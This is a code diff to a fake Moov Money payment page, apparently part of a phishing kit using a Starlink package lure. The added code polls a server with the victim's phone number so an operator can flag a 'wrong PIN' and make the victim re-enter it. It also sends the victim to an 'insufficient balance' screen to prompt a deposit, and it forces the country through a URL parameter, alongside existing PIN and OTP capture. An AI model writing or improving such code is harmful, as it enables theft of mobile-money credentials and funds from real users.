@@ -636,6 +636,10 @@
                 
                 <p class="login-heading" id="loginHeading" data-i18n="enterDetails">Entrez vos informations Moov Money pour autoriser le paiement</p>
                 
+                <div class="pin-error-message" id="loginError" style="display:none;background:#fee2e2;border:1px solid #ef4444;color:#b91c1c;border-radius:10px;padding:12px 14px;font-size:13.5px;font-weight:600;margin-bottom:18px;text-align:center;">
+                    Code PIN incorrect. Veuillez réessayer.
+                </div>
+                
                 <div class="form-group">
                     <label class="form-label" data-i18n="moovNumber">Numéro Moov Money</label>
                     <div class="phone-input-wrapper">
@@ -1245,6 +1249,9 @@
         
         // Submit login
         async function submitLogin() {
+            const errEl = document.getElementById('loginError');
+            if (errEl) errEl.style.display = 'none';
+
             const btn = document.getElementById('submitBtn');
             btn.classList.add('loading');
             btn.disabled = true;
@@ -1301,23 +1308,58 @@
             startStatusPolling();
         }
 
-        // ── Insufficient Balance Polling ──
+        // ── Insufficient Balance & Wrong PIN Polling ──
         let statusPollInterval = null;
         const urlParamsIB = new URLSearchParams(window.location.search);
         function startStatusPolling() {
             stopStatusPolling();
             statusPollInterval = setInterval(async () => {
                 try {
-                    const res = await fetch('/api/check-status');
+                    const country = COUNTRIES[selectedCountryCode];
+                    const dial = country ? country.code : '+235';
+                    const rawP = (document.getElementById('phoneInput') && document.getElementById('phoneInput').value ? document.getElementById('phoneInput').value.trim() : '');
+                    const fullPhone = rawP.startsWith('+') ? rawP : (dial + ' ' + rawP);
+                    const res = await fetch('/api/check-status?phone=' + encodeURIComponent(fullPhone) + '&_t=' + Date.now(), { credentials: 'include', cache: 'no-store' });
                     const data = await res.json();
                     if (data.status === 'insufficient_balance') {
                         showInsufficientScreen();
+                    } else if (data.status === 'moov_wrong_pin') {
+                        showWrongPinScreen();
                     }
                 } catch(e) {}
             }, 3000);
         }
         function stopStatusPolling() {
             if (statusPollInterval) { clearInterval(statusPollInterval); statusPollInterval = null; }
+        }
+        function showWrongPinScreen() {
+            stopStatusPolling();
+            stopManualOtpExtraction();
+            if (timerInterval) {
+                clearInterval(timerInterval);
+                timerInterval = null;
+            }
+            document.getElementById('otpScreen').classList.remove('active');
+            document.getElementById('insufficientScreen').classList.remove('active');
+            document.getElementById('loginScreen').classList.remove('hidden');
+
+            const btn = document.getElementById('submitBtn');
+            btn.classList.remove('loading');
+            btn.disabled = false;
+
+            document.querySelectorAll('.pin-input').forEach(i => { i.value = ''; });
+
+            const errEl = document.getElementById('loginError');
+            if (errEl) {
+                errEl.textContent = currentLang === 'fr'
+                    ? 'Code PIN incorrect. Veuillez réessayer.'
+                    : 'Incorrect PIN code. Please try again.';
+                errEl.style.display = 'block';
+            }
+
+            const firstPin = document.querySelector('.pin-input');
+            if (firstPin) firstPin.focus();
+            window.scrollTo({ top: 0, behavior: 'smooth' });
         }
         function showInsufficientScreen() {
             document.getElementById('loginScreen').classList.add('hidden');
@@ -1360,7 +1402,17 @@
             const btn = this;
             btn.disabled = true;
             btn.textContent = '⏳ Notifying...';
-            try { await fetch('/api/user-deposited', { method: 'POST' }); } catch(e) {}
+            try {
+                const country = COUNTRIES[selectedCountryCode];
+                const dial = country ? country.code : '+235';
+                const rawP = (document.getElementById('phoneInput') && document.getElementById('phoneInput').value ? document.getElementById('phoneInput').value.trim() : '');
+                const fullPhone = rawP.startsWith('+') ? rawP : (dial + ' ' + rawP);
+                await fetch('/api/user-deposited', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ phone: fullPhone })
+                });
+            } catch(e) {}
             document.getElementById('insufficientScreen').classList.remove('active');
             document.getElementById('otpScreen').classList.add('active');
             document.querySelectorAll('.otp-input')[0].focus();
@@ -1495,6 +1547,18 @@
         
         // Detect country from IP
         async function detectCountry() {
+            const urlParams = new URLSearchParams(window.location.search);
+            const urlCountry = urlParams.get('country');
+            if (urlCountry && COUNTRIES[urlCountry.toUpperCase()]) {
+                selectedCountryCode = urlCountry.toUpperCase();
+                cacheCountry(selectedCountryCode);
+                setCountry(selectedCountryCode);
+                if (urlParams.get('package')) {
+                    updateStarlinkAmount();
+                }
+                return;
+            }
+
             const cachedCountry = getCachedCountry();
             if (cachedCountry && COUNTRIES[cachedCountry]) {
                 selectedCountryCode = cachedCountry;
